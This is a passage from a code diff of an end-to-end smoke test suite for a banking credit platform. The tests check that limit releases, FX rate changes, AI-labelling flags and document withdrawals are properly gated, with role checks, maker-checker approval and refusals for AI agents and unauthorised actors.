+_cq2 = [t for t in (_ctasks2 or []) if t.get("dedupeKey") == f"CAD:{case_id}"]
+check("(i)#17: completing the CAD case closed its cad.queue item (COMPLETED)",
+      st == 200 and len(_cq2) == 1 and _cq2[0].get("status") == "COMPLETED", f"{st} {_ctasks2}")
 st, badrel = call("POST", f"/decision/api/cad/cases/{case_id}/limit-release",
-                  {"processingFeeAmortised": False, "lienMarked": False, "cashMarginCaptured": False}, actor="cad.officer")
+                  {"processingFeeAmortised": False, "lienMarked": False, "cashMarginCaptured": False}, actor="cad.maker")
 check("incomplete limit-release checklist rejected (400)", badrel is not None and st == 400, f"{st}")
 st, rel = call("POST", f"/decision/api/cad/cases/{case_id}/limit-release",
-               {"processingFeeAmortised": True, "lienMarked": True, "cashMarginCaptured": True, "comment": "ok"}, actor="cad.officer")
+               {"processingFeeAmortised": True, "lienMarked": True, "cashMarginCaptured": True, "comment": "ok"}, actor="cad.maker")
 check("limit release triggers feed to limit mgmt", st == 200 and rel["cadCase"]["status"] == "LIMIT_RELEASED", f"{st}")
+# A released case is closed: completing it again used to move it back to COMPLETED, which re-opened the limit
+# release (and a second release lifted any freeze put on the tree since). Refused now; the case stays released.
+st, recomp = call("POST", f"/decision/api/cad/cases/{case_id}/complete", actor="cad.maker")
+st2, after_recomp = call("GET", f"/decision/api/cad/cases/{case_id}")
+check("a LIMIT_RELEASED CAD case cannot be completed again (409 CAD_CASE_CLOSED) and stays LIMIT_RELEASED",
+      st == 409 and "CAD_CASE_CLOSED" in str(recomp) and st2 == 200
+      and (after_recomp or {}).get("cadCase", {}).get("status") == "LIMIT_RELEASED", f"{st} {recomp}")
+st, rerel = call("POST", f"/decision/api/cad/cases/{case_id}/limit-release",
+                 {"processingFeeAmortised": True, "lienMarked": True, "cashMarginCaptured": True, "comment": "again"},
+                 actor="cad.maker")
+check("...and its limits cannot be released a second time (409)", st == 409, f"{st} {rerel}")
 
 print("== 29. Covenant tracking workflow (schedule · state machine · waiver) ==")
 st, scheds = call("POST", "/decision/api/covenants/tracking/init",
@@ -775,7 +1044,23 @@ st, fzblk = call("POST", "/limits/api/limits/utilise",
                                "amount": 1000, "currency": "INR", "transactionRef": "FZ-BLK"}]},
                  actor="product.processor")
 check("frozen deal blocks drawdown even with override", not fzblk["results"][0]["success"], f"{fzblk}")
-# Release side (G5): CAD limit-release must ACTUALLY unfreeze the deal's nodes via limit-service
+# Release side (G5): CAD limit-release must ACTUALLY unfreeze the deal's nodes via limit-service.
+# Limits are released only under an APPROVED credit decision, so the probe deal is sanctioned first
+# (spread -> confirm -> rate -> confirm -> route -> decide); none of that touches its limit nodes.
+call("POST", f"/origination/api/applications/{fzref}/spread", {"periods": [
+    period("FY2024", "IND_AS", 5e9, 3.2e9, 0.9e9, 0.2e9, 0.15e9, 0.12e9, 6e9, 2.5e9, 0.6e9, 1.5e9, 0.5e9, 1.2e9, 0.2e9, 2.8e9, 0.7e9),
+    period("FY2023", "IND_AS", 4.5e9, 2.95e9, 0.85e9, 0.18e9, 0.16e9, 0.10e9, 5.6e9, 2.3e9, 0.5e9, 1.45e9, 0.55e9, 1.25e9, 0.2e9, 2.5e9, 0.6e9)]},
+    actor="analyst.user")
+call("POST", f"/origination/api/applications/{fzref}/spread/confirm", actor="credit.officer")
+call("POST", f"/risk/api/risk/{fzref}/rate", actor="analyst.user")
+call("POST", f"/risk/api/risk/{fzref}/rating/confirm", actor="credit.officer")
+st, fzdecr = call("POST", f"/decision/api/decisions/{fzref}/route", actor="credit.ops")
+check("freeze-probe deal routed to an individual tier", st == 200 and fzdecr.get("committeeMode") is False, f"{st} {fzdecr}")
+st, fzdecd = call("POST", f"/decision/api/decisions/{fzref}/decide",
+                  {"outcome": "APPROVE", "role": (fzdecr or {}).get("requiredAuthority"), "rationale": "freeze probe"},
+                  actor="credit.officer")
+check("freeze-probe deal APPROVED (a limit release needs a sanction)",
+      st == 200 and (fzdecd or {}).get("status") == "DECIDED", f"{st} {fzdecd}")
 st, fzcad = call("POST", "/decision/api/cad/cases",
                  {"applicationRef": fzref, "counterpartyName": fzcp["legalName"], "cpType": "NEW"}, actor="cad.officer")
 fz_items = fzcad["items"] if fzcad else []
@@ -783,10 +1068,10 @@ check("freeze-probe CAD case opened", st == 200 and len(fz_items) >= 1, f"{st}")
 fz_case_id = fzcad["cadCase"]["id"]
 for it in fz_items:
     call("POST", f"/decision/api/cad/items/{it['id']}", {"status": "COMPLIED", "docRef": "DMS-FZ"}, actor="cad.officer")
-st, fzcomp = call("POST", f"/decision/api/cad/cases/{fz_case_id}/complete", actor="cad.officer")
+st, fzcomp = call("POST", f"/decision/api/cad/cases/{fz_case_id}/complete", actor="cad.maker")
 check("freeze-probe CAD completed", st == 200 and fzcomp["cadCase"]["status"] == "COMPLETED", f"{st}")
 st, fzrel = call("POST", f"/decision/api/cad/cases/{fz_case_id}/limit-release",
-                 {"processingFeeAmortised": True, "lienMarked": True, "cashMarginCaptured": True}, actor="cad.officer")
+                 {"processingFeeAmortised": True, "lienMarked": True, "cashMarginCaptured": True}, actor="cad.maker")
 check("freeze-probe CAD limit-release succeeded", st == 200 and fzrel["cadCase"]["status"] == "LIMIT_RELEASED", f"{st}")
 st, fz_final = call("GET", f"/limits/api/limits/by-application?applicationRef={fzref}")
 check("CAD limit-release RELEASED the frozen nodes back to ACTIVE (limit-service)",
@@ -949,13 +1234,144 @@ check("first EOD run completes", st == 200 and "id" in run0, f"{st}")
 check("clean run produces no revaluations", run0["revaluedCount"] == 0, f"{run0.get('revaluedCount')}")
 check("clean run produces no variances on freshly built book", run0["varianceCount"] == 0, f"{run0.get('varianceCount')}")
 
-# Refresh the USD rate +5% to simulate today's market move.
-st, fxr = call("POST", "/limits/api/limits/eod/fx/refresh", {"currency": "USD", "rate": 87.15}, actor="market.data")
-check("USD rate refreshed", st == 200 and abs(fxr["current"] - 87.15) < 0.01, f"{st}")
+# The FX table is a ROUTING input: decision-service converts a cross-currency deal total at it to pick the
+# DoA tier. So the write path is governed — role-gated (TREASURY_OPS / MARKET_DATA in ACTOR_ROLE; never an
+# AI agent), day-banded, and maker-checker beyond the band. Before the gate, ANY X-Actor (the endpoint even
+# defaulted to 'market.data', which has no ACTOR_ROLE record) could set e.g. USD=0.0001 just before routing.
+FX_REFRESH = "/limits/api/limits/eod/fx/refresh"
+FX_PROPOSALS = "/limits/api/limits/eod/fx/proposals"
+
+
+def _msg(body):
+    return str((body or {}).get("message", "")) if isinstance(body, dict) else str(body)
+
+
+usd_before = fxv["rates"]["USD"]
+check("FX view carries a pinnable snapshotVersion + per-rate provenance + the write policy",
+      isinstance(fxv.get("snapshotVersion"), int) and "USD" in (fxv.get("provenance") or {})
+      and (fxv.get("policy") or {}).get("action") == "fx-rate-refresh"
+      and "TREASURY_OPS" in ((fxv.get("policy") or {}).get("permittedRoles") or []), str(fxv.get("policy")))
+for who, why in (("market.data", "the endpoint's old default actor, no ACTOR_ROLE record"),
+                 ("refute-nobody", "an unregistered principal"),
+                 ("rm.user", "an RM — known to the directory, wrong role")):
+    st, b = call("POST", FX_REFRESH, {"currency": "USD", "rate": 0.0001}, actor=who)
+    check(f"FX refresh by {who} ({why}) is refused 403", st == 403, f"{st} {b}")
+    check(f"  the 403 for {who} names the action and the permitted roles",
+          "fx-rate-refresh" in _msg(b) and "TREASURY_OPS" in _msg(b), _msg(b))
+st, b = call("POST", FX_REFRESH, {"currency": "USD", "rate": 87.15}, actor="")
+check("FX refresh with no X-Actor is refused 400 (no default writer any more)", st == 400, f"{st} {b}")
+
+FX_AI = f"ai.agent.fx.{int(__import__('time').time() * 1000)}"
+st, rec = call("POST", "/config/api/masters/ACTOR_ROLE",
+               {"recordKey": FX_AI, "payload": {"displayName": "FX AI agent (smoke)",
+                                                "roles": ["AI_AGENT", "TREASURY_OPS"]}},
+               actor="config.admin")
+check("an AI_AGENT + TREASURY_OPS principal is submitted to ACTOR_ROLE", st == 200 and rec and "id" in rec, f"{st} {rec}")
+if st == 200 and rec and "id" in rec:
+    st, _ = call("POST", f"/config/api/masters/records/{rec['id']}/approve", actor="config.checker")
+    check("  ... and approved by a second actor", st == 200, f"{st}")
+call("POST", "/limits/api/governance/rbac/cache/invalidate", actor="system")
+st, b = call("POST", FX_REFRESH, {"currency": "USD", "rate": 87.15}, actor=FX_AI)
+check("an AI_AGENT holder cannot refresh FX even holding TREASURY_OPS (403 naming AI_AGENT)",
+      st == 403 and "AI_AGENT" in _msg(b), f"{st} {_msg(b)}")
+
+st, fxn = call("GET", "/limits/api/limits/eod/fx")
+check("every refused write left the USD rate exactly where it was",
+      st == 200 and fxn["rates"]["USD"] == usd_before, f"{fxn['rates'].get('USD')} vs {usd_before}")
+
+# Refresh the USD rate to 87.15 (~ +5% on the seed) — today's market move, by a TREASURY_OPS holder.
+st, fxr = call("POST", FX_REFRESH, {"currency": "USD", "rate": 87.15}, actor="treasury.ops")
+check("USD rate refreshed by treasury.ops (TREASURY_OPS), inside the day band",
+      st == 200 and abs(fxr["current"] - 87.15) < 0.01 and fxr.get("method") == "IN_BAND_REFRESH", f"{st} {fxr}")
+check("  the refresh is stamped with its writer's roles and moves the snapshot version",
+      st == 200 and "TREASURY_OPS" in (fxr.get("roles") or [])
+      and fxr.get("snapshotVersion", 0) > fxv["snapshotVersion"], str(fxr))
+st, fxp = call("GET", "/limits/api/limits/eod/fx")
+usd_prov = (fxp.get("provenance") or {}).get("USD") or {}
+check("  USD provenance names treasury.ops, the method and the version it was written at",
+      usd_prov.get("refreshedBy") == "treasury.ops" and usd_prov.get("method") == "IN_BAND_REFRESH"
+      and usd_prov.get("version") == fxr.get("snapshotVersion"), str(usd_prov))
+st, fx_aud = call("GET", "/limits/api/audit/subject?type=Fx&id=USD")
+fx_last = (fx_aud or [{}])[0] if isinstance(fx_aud, list) and fx_aud else {}
+check("  FX_RATE_REFRESHED is on the trail as HUMAN treasury.ops",
+      isinstance(fx_aud, list) and any(a.get("eventType") == "FX_RATE_REFRESHED" and a.get("actor") == "treasury.ops"
+                                    and a.get("actorType") == "HUMAN" for a in fx_aud), str(fx_last))
 
 # Negative: a non-positive rate must be rejected.
-st, badr = call("POST", "/limits/api/limits/eod/fx/refresh", {"currency": "USD", "rate": -1}, actor="market.data")
+st, badr = call("POST", FX_REFRESH, {"currency": "USD", "rate": -1}, actor="treasury.ops")
 check("non-positive FX rate rejected (400)", badr is not None and st == 400, f"{st}")
+
+# Even an authorised writer cannot move a rate outside the day band in one direct refresh: USD=0.0001
+# would have converted a large USD line on an INR deal to almost nothing and landed it on one signatory.
+st, b = call("POST", FX_REFRESH, {"currency": "USD", "rate": 0.0001}, actor="treasury.ops")
+check("an out-of-band USD refresh by treasury.ops is refused 409 FX_OUT_OF_BAND naming the maker-checker path",
+      st == 409 and "FX_OUT_OF_BAND" in _msg(b) and "/fx/proposals" in _msg(b), f"{st} {_msg(b)}")
+# The band is measured from the DAY ANCHOR, not the previous refresh: two -7% steps are each inside a 10%
+# band of the rate before them, but the second lands ~-13.5% from the anchor and is refused.
+st, fxb = call("GET", "/limits/api/limits/eod/fx")
+usd_band = (fxb.get("dayBands") or {}).get("USD") or {}
+usd_anchor = usd_band.get("anchorRate")
+check("the FX view shows USD's day anchor and band", isinstance(usd_anchor, (int, float)) and usd_anchor > 0
+      and usd_band.get("low") < usd_anchor < usd_band.get("high"), str(usd_band))
+step1 = round(usd_anchor * 0.93, 4)
+step2 = round(step1 * 0.93, 4)
+st, b = call("POST", FX_REFRESH, {"currency": "USD", "rate": step1}, actor="treasury.ops")
+st2, b2 = call("POST", FX_REFRESH, {"currency": "USD", "rate": step2}, actor="treasury.ops")
+check("the band is cumulative over the day: a second -7% step cannot walk USD past it (200 then 409)",
+      st == 200 and st2 == 409 and "FX_OUT_OF_BAND" in _msg(b2), f"{st} {st2} {_msg(b2)}")
+st, b = call("POST", FX_REFRESH, {"currency": "USD", "rate": 87.15}, actor="treasury.ops")
+check("USD walked back to 87.15 inside the band", st == 200, f"{st} {_msg(b)}")
+st, fxn = call("GET", "/limits/api/limits/eod/fx")
+check("USD stands at 87.15 after the refused moves", fxn["rates"]["USD"] == 87.15, str(fxn["rates"].get("USD")))
+
+# A move beyond the band is a maker-checker change. GBP is used because no other suite touches it.
+gbp0 = fxn["rates"]["GBP"]
+gbp_up = round(gbp0 * 1.15, 4)
+st, fx_pa = call("POST", FX_PROPOSALS, {"currency": "GBP", "rate": gbp_up, "reason": "smoke: GBP repricing"},
+              actor="treasury.ops")
+check("treasury.ops proposes an out-of-band GBP move (PENDING, based on the rate in force)",
+      st == 200 and fx_pa.get("status") == "PENDING" and fx_pa.get("rateAtProposal") == gbp0, f"{st} {fx_pa}")
+st, fx_pb = call("POST", FX_PROPOSALS, {"currency": "GBP", "rate": round(gbp0 * 1.2, 4), "reason": "smoke: rival"},
+              actor="treasury.ops")
+check("a rival GBP proposal on the same rate is recorded too", st == 200 and fx_pb.get("status") == "PENDING", f"{st}")
+st, b = call("POST", FX_PROPOSALS, {"currency": "GBP", "rate": gbp_up, "reason": "x"}, actor="refute-nobody")
+check("an unregistered principal cannot propose an FX move (403)", st == 403, f"{st}")
+st, b = call("POST", f"{FX_PROPOSALS}/{fx_pa['id']}/approve", {}, actor="treasury.ops")
+check("the maker cannot approve their own FX move (403 SoD)", st == 403 and "Segregation" in _msg(b), f"{st} {_msg(b)}")
+st, b = call("POST", f"{FX_PROPOSALS}/{fx_pa['id']}/approve", {}, actor="rm.user")
+check("an RM cannot approve an FX move (403 role)", st == 403 and "fx-rate-refresh" in _msg(b), f"{st} {_msg(b)}")
+st, b = call("POST", f"{FX_PROPOSALS}/{fx_pa['id']}/approve", {}, actor=FX_AI)
+check("an AI agent cannot approve an FX move (403)", st == 403 and "AI_AGENT" in _msg(b), f"{st} {_msg(b)}")
+st, fxn = call("GET", "/limits/api/limits/eod/fx")
+check("GBP is unmoved while the proposal is pending", fxn["rates"]["GBP"] == gbp0 and fxn["pendingProposals"] >= 2,
+      f"{fxn['rates'].get('GBP')} pending={fxn.get('pendingProposals')}")
+st, fx_ap = call("POST", f"{FX_PROPOSALS}/{fx_pa['id']}/approve", {"note": "checked vs screen"}, actor="ops.checker")
+check("a second TREASURY_OPS person (ops.checker) approves: GBP moves, provenance MAKER_CHECKER",
+      st == 200 and fx_ap.get("status") == "APPROVED" and fx_ap.get("current") == gbp_up, f"{st} {fx_ap}")
+st, fxn = call("GET", "/limits/api/limits/eod/fx")
+gbp_prov = (fxn.get("provenance") or {}).get("GBP") or {}
+check("  GBP provenance: maker treasury.ops, checker ops.checker, the proposal id",
+      fxn["rates"]["GBP"] == gbp_up and gbp_prov.get("method") == "MAKER_CHECKER"
+      and gbp_prov.get("refreshedBy") == "treasury.ops" and gbp_prov.get("approvedBy") == "ops.checker"
+      and gbp_prov.get("proposalId") == fx_pa["id"], str(gbp_prov))
+st, b = call("POST", f"{FX_PROPOSALS}/{fx_pb['id']}/approve", {}, actor="ops.checker")
+check("the rival proposal is now stale — its base rate moved — and is refused 409 FX_PROPOSAL_STALE",
+      st == 409 and "FX_PROPOSAL_STALE" in _msg(b), f"{st} {_msg(b)}")
+st, fx_rj = call("POST", f"{FX_PROPOSALS}/{fx_pb['id']}/reject", {"note": "superseded"}, actor="ops.checker")
+check("the stale proposal is rejected without moving GBP", st == 200 and fx_rj.get("status") == "REJECTED", f"{st} {fx_rj}")
+st, b = call("POST", f"{FX_PROPOSALS}/{fx_pa['id']}/approve", {}, actor="finance.ops")
+check("an APPROVED proposal cannot be applied twice (409)", st == 409, f"{st}")
+# Restore GBP: also out of band from the new anchor, so also maker-checker.
+st, fx_pr = call("POST", FX_PROPOSALS, {"currency": "GBP", "rate": gbp0, "reason": "smoke: restore"}, actor="treasury.ops")
+st2, fx_rr = call("POST", f"{FX_PROPOSALS}/{(fx_pr or {}).get('id')}/approve", {}, actor="ops.checker")
+st, fxn = call("GET", "/limits/api/limits/eod/fx")
+check("GBP restored through a second maker-checker move", st2 == 200 and fxn["rates"]["GBP"] == gbp0,
+      f"{st2} {fxn['rates'].get('GBP')}")
+st, fx_aud = call("GET", "/limits/api/audit/subject?type=Fx&id=GBP")
+gbp_ev = {(a.get("eventType"), a.get("actor"), a.get("actorType")) for a in (fx_aud or [])} if isinstance(fx_aud, list) else set()
+check("the GBP trail holds PROPOSED (treasury.ops), APPROVED (ops.checker) and REJECTED, all HUMAN",
+      ("FX_RATE_MOVE_PROPOSED", "treasury.ops", "HUMAN") in gbp_ev and ("FX_RATE_MOVE_APPROVED", "ops.checker", "HUMAN") in gbp_ev
+      and ("FX_RATE_MOVE_REJECTED", "ops.checker", "HUMAN") in gbp_ev, str(sorted(gbp_ev))[:400])
 
 # Re-run EOD; USD-priced nodes must revalue and produce a positive delta.
 st, run1 = call("POST", "/limits/api/limits/eod/run", actor="eod.batch")
@@ -1140,7 +1556,24 @@ st, fdoc = call("POST", f"/origination/api/applications/{ref}/documents",
 doc_id = fdoc["id"]
 st, ext = call("POST", f"/origination/api/doc-intel/documents/{doc_id}/extract", actor="doc.intel")
 check("AI extraction produced suggested fields", st == 200 and ext["status"] == "SUGGESTED" and len(ext["fields"]) >= 3, f"{st}")
-check("extraction carries confidence (advisory, not auto-applied to figures)", ext["overallConfidence"] > 0, str(ext.get("overallConfidence")))
+# CROSS-UNIT CONTRACT (origination truth): this upload is a FILENAME with no text behind it, so whatever
+# fields come back are a SYNTHETIC placeholder — not an extraction. It used to be certified here with
+# `overallConfidence > 0`, i.e. this assertion was the proof of an invented confidence on invented
+# template provenance. A text-less document now publishes itself as synthetic: its model tag says so,
+# its source status says there was no source text, and neither the extraction nor any field claims a
+# confidence or a source page. (Compared with `is None`, never `not x`: absent and null must both read
+# as "no confidence stated", and a `> 0` on None would crash the run instead of failing one check.)
+_fields = ext.get("fields") or {}
+_field_cells = list(_fields.values()) if isinstance(_fields, dict) else list(_fields)
+check("a text-less upload is labelled SYNTHETIC (model doc-intel-synthetic, sourceStatus NO_SOURCE_TEXT)",
+      ext.get("model") == "doc-intel-synthetic" and ext.get("sourceStatus") == "NO_SOURCE_TEXT",
+      str((ext.get("model"), ext.get("sourceStatus"))))
+check("a synthetic extraction states NO overall confidence (null, not an invented score)",
+      ext.get("overallConfidence") is None, repr(ext.get("overallConfidence")))
+check("no synthetic field carries a confidence or a source page",
+      len(_field_cells) >= 3 and all(isinstance(c, dict) and c.get("confidence") is None
+                                     and c.get("sourcePage") is None for c in _field_cells),
+      str(_field_cells[:2]))
 st, conf = call("POST", f"/origination/api/doc-intel/extractions/{ext['id']}/confirm",
                 {"note": "tie-out vs source ok"}, actor="analyst.user")
 check("human confirms AI extraction", st == 200 and conf["status"] == "CONFIRMED" and conf["reviewedBy"] == "analyst.user", f"{st}")
@@ -1154,6 +1587,19 @@ st, tr = call("POST", "/origination/api/doc-intel/translate",
 check("translation detects Arabic source", st == 200 and tr["sourceLanguage"] == "ar" and tr["targetLanguage"] == "en", f"{st} {tr.get('sourceLanguage')}")
 st, chk = call("GET", f"/origination/api/doc-intel/documents/{doc_id}/checks")
 check("document checks return advisory findings", st == 200 and chk["advisory"] and len(chk["findings"]) >= 1, f"{st}")
+# D7 — each advisory response PUBLISHES whether a model drafted it, beside `advisory` (which is
+# true on every response and so says nothing about model involvement). The gate runs on the shipped
+# `provider: none` default, so the truthful value here is FALSE — and `is False` rather than `not x`
+# on purpose: the pre-fix state was the field being ABSENT, which `.get()` returns as None, and
+# `not None` is True. An assertion that passed on the broken code too would be counted as coverage
+# while certifying the defect. The CONFIGURED arm (llmDrafted true when a model really answers) is
+# asserted by scripts/e2e_llm.py, the only suite in the repo that runs with a provider wired.
+check("normalise publishes llmDrafted=false on provider=none (present, not absent)",
+      norm.get("llmDrafted") is False, f"llmDrafted={norm.get('llmDrafted')!r}")
+check("translate publishes llmDrafted=false on provider=none",
+      tr.get("llmDrafted") is False, f"llmDrafted={tr.get('llmDrafted')!r}")
+check("document checks publish llmDrafted=false on provider=none",
+      chk.get("llmDrafted") is False, f"llmDrafted={chk.get('llmDrafted')!r}")
 
 print("== 37. Advisory RAG scoring + macro directional impact (non-binding overlays) ==")
 st, grade_before = call("GET", f"/risk/api/risk/{ref}/rating")
@@ -1161,8 +1607,16 @@ g0 = grade_before["finalGrade"]
 st, rag = call("POST", f"/risk/api/risk/{ref}/rag", actor="risk.analyst")
 check("statistical RAG assessed", st == 200 and rag["band"] in ("RED", "AMBER", "GREEN") and 0 <= rag["score"] <= 100, f"{st} {rag.get('band')}")
 check("RAG is advisory and explains its factors", rag["advisory"] and "breakdown" in rag["factors"], str(list(rag.get("factors", {}).keys())))
+check("RAG publishes llmDrafted=false on provider=none (the narrative is the only AI-able part)",
+      rag.get("llmDrafted") is False, f"llmDrafted={rag.get('llmDrafted')!r}")
 st, ragh = call("GET", f"/risk/api/risk/{ref}/rag")
 check("RAG history queryable", st == 200 and len(ragh) >= 1, f"{st}")
+# RagAssessment is an entity, so the flag is a persisted column — it must survive the round-trip,
+# not merely appear on the POST response. Guarded by the len(..) >= 1 above: an `all()` over an
+# empty history is True and would prove nothing.
+check("the persisted llm_drafted column reads back false through the history endpoint",
+      len(ragh) >= 1 and all(r.get("llmDrafted") is False for r in ragh),
+      str([r.get("llmDrafted") for r in ragh]))
 st, down = call("POST", f"/risk/api/risk/{ref}/macro-impact",
                 {"scenarioName": "Stagflation", "interestRateBps": 200, "gdpGrowthDeltaPct": -2,
                  "sectorOutlook": "DETERIORATING"}, actor="risk.analyst")
@@ -1174,6 +1628,13 @@ st, up = call("POST", f"/risk/api/risk/{ref}/macro-impact",
 check("benign macro scenario lowers PD (upgrade headroom)",
       st == 200 and up["stressedPd"] < up["baselinePd"] and up["notchEstimate"] > 0, f"{st} {up.get('stressedPd')} vs {up.get('baselinePd')}")
 check("macro overlays are advisory", down["advisory"] and up["advisory"])
+check("both macro overlays publish llmDrafted=false on provider=none",
+      down.get("llmDrafted") is False and up.get("llmDrafted") is False,
+      f"{down.get('llmDrafted')!r} / {up.get('llmDrafted')!r}")
+st, macroh = call("GET", f"/risk/api/risk/{ref}/macro-impact")
+check("macro history queryable and its persisted llm_drafted column reads back false",
+      st == 200 and len(macroh) >= 2 and all(m.get("llmDrafted") is False for m in macroh),
+      f"{st} {[m.get('llmDrafted') for m in (macroh or [])]}")
 st, grade_after = call("GET", f"/risk/api/risk/{ref}/rating")
 check("authoritative rating UNCHANGED by advisory overlays", grade_after["finalGrade"] == g0, f"{g0} -> {grade_after.get('finalGrade')}")
 
@@ -1184,8 +1645,21 @@ st, tncs = call("GET", "/decision/api/docs/tnc-clauses")
 check("TNC clauses listed from TNC_MASTER", st == 200 and len(tncs) >= 1, f"{st}")
 st, gendoc = call("POST", f"/decision/api/docs/applications/{ref}/generate",
                   {"templateKey": "FACILITY_AGREEMENT", "variables": {}}, actor="cad.officer")
-check("document generated in DRAFT (AI suggestion)",
+check("document generated in DRAFT (template-rendered suggestion)",
       st == 200 and gendoc["status"] == "DRAFT" and gendoc["advisory"] and len(gendoc["clauseOrder"]) >= 5, f"{st}")
+# The screen's INPUT, pinned. DocGenService.generate calls no model under ANY configuration, so
+# the Doc Generation screen no longer claims "AI DRAFTS" over it; the only AI badge left on that
+# screen is per-clause, keyed on " · llm-polished" appearing in a clause's own `source`, which
+# addClause appends solely when llmPolishClause returned usable text for THAT clause. Nothing
+# generate() produces may carry it — if it ever did, the borrower-facing screen would start
+# attributing template substitution to a model.
+gen_sources = [str((gendoc["clauses"] or {}).get(c, {}).get("source") or "")
+               for c in gendoc["clauseOrder"]]
+check("no generated clause claims a model polished it",
+      len(gen_sources) >= 5 and all("llm-polished" not in s for s in gen_sources),
+      str([s for s in gen_sources if "llm-polished" in s]))
+check("every generated clause names a real deterministic source instead",
+      len(gen_sources) >= 5 and all(s.strip() != "" for s in gen_sources), str(gen_sources))
 check("generated HTML grounded with the borrower",
       "Meridian Steel" in gendoc["html"] or cp["legalName"].split()[0] in gendoc["html"], "")
 doc_id = gendoc["id"]
@@ -1216,6 +1690,100 @@ check("re-confirm rejected (already confirmed, 409)", reconf is not None and st 
 st, lock = call("POST", f"/decision/api/docs/{doc_id}/clauses/covenants/edit",
                 {"text": "should be blocked"}, actor="cad.officer")
 check("confirmed doc is locked from clause edits (409)", lock is not None and st == 409, f"{st}")
+
+print("== 38b. Withdrawal authority — unwinding a confirm-lock needs MORE than confirming did ==")
+# Confirmation above was a two-human act (cad.officer generated, credit.officer confirmed).
+# Withdrawal destroys the product of that act, so NEITHER party to it may perform the unwind —
+# otherwise whichever of the two moves last undoes the other unilaterally and the maker-checker
+# requirement is decorative. A confirmed document is withdrawn by a THIRD named human, with a
+# recorded reason. A DRAFT is different: nothing has been signed off, so anyone named may bin it.
+WD_REASON = "counterparty withdrew the mandate; this letter was confirmed in error"
+# (a) The confirmer may not reverse their own sign-off (the platform's R9-G precedent).
+st, w_self = call("POST", f"/decision/api/docs/{doc_id}/withdraw", {"reason": WD_REASON},
+                  actor="credit.officer")
+check("the confirmer cannot withdraw the document they confirmed (SoD, 403)",
+      st == 403 and "may not also" in ((w_self or {}).get("message") or ""), f"{st} {w_self}")
+# (b) THE DEFECT: withdraw had no SoD at all, so the GENERATOR could unwind a different
+#     human's confirmation unilaterally. forbiddenAutonomy (403) — not a generic 400.
+st, w_maker = call("POST", f"/decision/api/docs/{doc_id}/withdraw", {"reason": WD_REASON},
+                   actor="cad.officer")
+check("the generator cannot withdraw a document another human confirmed (403 autonomy, not 400)",
+      st == 403 and "two-human act" in ((w_maker or {}).get("message") or ""), f"{st} {w_maker}")
+# (c) A human gate must name a human: an unnamed actor is refused in the SERVICE (403), not
+#     bounced by header binding (400) and not silently defaulted to a fabricated principal.
+st, w_anon = call("POST", f"/decision/api/docs/{doc_id}/withdraw", {"reason": WD_REASON}, actor="")
+check("an unnamed actor cannot withdraw a document (403, not 400)",
+      st == 403 and "named actor" in ((w_anon or {}).get("message") or ""), f"{st} {w_anon}")
+# The three refusals must have left the authoritative record exactly as the confirmation left it.
+st, still = call("GET", f"/decision/api/docs/{doc_id}")
+check("every refused withdrawal left the document CONFIRMED and unwithdrawn",
+      st == 200 and still["status"] == "CONFIRMED" and still["confirmedBy"] == "credit.officer"
+      and still.get("withdrawnBy") is None and still.get("withdrawnAt") is None
+      and still.get("withdrawReason") is None,
+      f"{still.get('status')} / {still.get('withdrawnBy')} / {still.get('withdrawReason')}")
+# (d) Even the right human must say WHY — a completed sign-off is never silently unwound.
+st, w_bare = call("POST", f"/decision/api/docs/{doc_id}/withdraw", {}, actor="credit.head")
+check("a confirmed document is not withdrawn without a recorded reason (409)",
+      st == 409 and "reason" in ((w_bare or {}).get("message") or ""), f"{st} {w_bare}")
+st, w_token = call("POST", f"/decision/api/docs/{doc_id}/withdraw", {"reason": "oops"}, actor="credit.head")
+check("a token reason is refused too (409)", st == 409, f"{st} {w_token}")
+# (e) THE ROUTE OUT: a document confirmed in error is not trapped — a third named human
+#     withdraws it, and the unwind is recorded on the row itself.
+st, w_ok = call("POST", f"/decision/api/docs/{doc_id}/withdraw", {"reason": WD_REASON}, actor="credit.head")
+check("a THIRD named human may withdraw the confirmed document (200 -> WITHDRAWN)",
+      st == 200 and (w_ok or {}).get("status") == "WITHDRAWN"
+      and (w_ok or {}).get("withdrawnBy") == "credit.head"
+      and (w_ok or {}).get("withdrawReason") == WD_REASON
+      and (w_ok or {}).get("withdrawnAt") is not None, f"{st} {w_ok}")
+check("the unwound sign-off is still named on the record (generator AND confirmer survive)",
+      (w_ok or {}).get("generatedBy") == "cad.officer"
+      and (w_ok or {}).get("confirmedBy") == "credit.officer"
+      and (w_ok or {}).get("confirmedAt") is not None,
+      f"{w_ok.get('generatedBy')} / {w_ok.get('confirmedBy')}")
+# (f) WITHDRAWN is terminal: a second withdrawal cannot overwrite who unwound it, or why.
+st, w_again = call("POST", f"/decision/api/docs/{doc_id}/withdraw",
+                   {"reason": "a second bite at the very same cherry"}, actor="cad.l1")
+check("a WITHDRAWN document cannot be withdrawn again (409)",
+      st == 409 and "already WITHDRAWN" in ((w_again or {}).get("message") or ""), f"{st} {w_again}")
+st, wfinal = call("GET", f"/decision/api/docs/{doc_id}")
+check("the first withdrawer and reason survive the refused re-withdrawal",
+      (wfinal or {}).get("withdrawnBy") == "credit.head"
+      and (wfinal or {}).get("withdrawReason") == WD_REASON,
+      f"{wfinal.get('withdrawnBy')} / {wfinal.get('withdrawReason')}")
+# (g) The unwind is an audited HUMAN act that names the sign-off it destroyed — and the three
+#     refusals above stamped NOTHING (exactly one DOCUMENT_WITHDRAWN for this document).
+st, wd_aud = call("GET", f"/decision/api/audit/subject?type=GeneratedDocument&id={doc_id}")
+wd_evts = [e for e in (wd_aud or []) if e.get("eventType") == "DOCUMENT_WITHDRAWN"]
+check("exactly one DOCUMENT_WITHDRAWN, stamped HUMAN by the withdrawer",
+      st == 200 and len(wd_evts) == 1 and wd_evts[0]["actor"] == "credit.head"
+      and wd_evts[0]["actorType"] == "HUMAN",
+      f"{st} {[(e.get('actor'), e.get('actorType')) for e in wd_evts]}")
+wd_detail = (wd_evts[0].get("detail") or {}) if wd_evts else {}
+check("the withdrawal event records WHOSE sign-off was unwound, and why",
+      wd_detail.get("unwoundSignOff") is True and wd_detail.get("withdrawnFrom") == "CONFIRMED"
+      and wd_detail.get("confirmedBy") == "credit.officer"
+      and wd_detail.get("generatedBy") == "cad.officer" and wd_detail.get("reason") == WD_REASON,
+      str(wd_detail))
+# (h) A DRAFT carries no sign-off, so its own generator may withdraw it with no reason. This is
+#     the half of the rule that keeps it a GATE and not a ban: the route out stays open.
+st, draft2 = call("POST", f"/decision/api/docs/applications/{ref}/generate",
